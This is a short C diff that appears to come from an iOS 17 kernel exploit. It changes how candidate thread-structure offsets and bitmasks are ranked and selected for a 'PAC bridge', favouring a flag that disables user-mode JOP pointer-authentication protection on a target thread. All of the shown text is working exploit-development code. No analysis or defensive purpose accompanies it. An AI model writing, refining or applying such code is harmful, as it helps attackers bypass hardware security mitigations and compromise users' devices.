@@ -965,12 +965,15 @@ static bool rc_rank_cand_higher(const RcFlagsCand *a, const RcFlagsCand *b)
     bool aCleanMask = (a->sw1 < 0x10000U && a->sw2 < 0x10000U && a->tw < 0x10000U);
     bool bCleanMask = (b->sw1 < 0x10000U && b->sw2 < 0x10000U && b->tw < 0x10000U);
     if (aCleanMask != bCleanMask) return aCleanMask;
+    bool aBit0 = (a->mask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT);
+    bool bBit0 = (b->mask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT);
+    bool aNearBit0 = (a->nearJop && aBit0 && a->majorityTargetZero);
+    bool bNearBit0 = (b->nearJop && bBit0 && b->majorityTargetZero);
+    if (aNearBit0 != bNearBit0) return aNearBit0;
     if (a->allTargetMatch != b->allTargetMatch) return a->allTargetMatch;
     if (a->majorityTargetZero != b->majorityTargetZero) return a->majorityTargetZero;
     if (a->zeroExact != b->zeroExact) return a->zeroExact > b->zeroExact;
     if (a->nearJop != b->nearJop) return a->nearJop;
-    bool aBit0 = (a->mask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT);
-    bool bBit0 = (b->mask == ARM_MACHINE_THREAD_DISABLE_USER_JOP_BIT);
     if (aBit0 != bBit0) return aBit0;
     if (a->zeroMask != b->zeroMask) return a->zeroMask > b->zeroMask;
     if (a->exactSelfMatch != b->exactSelfMatch) return a->exactSelfMatch;
@@ -1243,11 +1246,11 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
     uint32_t tssOffs[64] = {0};
     uint32_t tssMasks[64] = {0};
     int tssCount = 0;
-    // Prefer bits clear on ALL sampled target threads first; never pick a bit already set on targetThreadAddr.
+    // Prefer verified nearJop/bit0 and all-target-clear bits that are clear on targetThreadAddr.
     for (int i = 0; i < nCands && tssCount < 64; i++) {
         if (__builtin_popcount(cands[i].mask) == 1 &&
-            cands[i].allTargetMatch &&
-            (cands[i].tw & cands[i].mask) == 0) {
+            (cands[i].tw & cands[i].mask) == 0 &&
+            (cands[i].allTargetMatch || (cands[i].nearJop && cands[i].majorityTargetZero))) {
             tssOffs[tssCount] = cands[i].off;
             tssMasks[tssCount] = cands[i].mask;
             tssCount++;
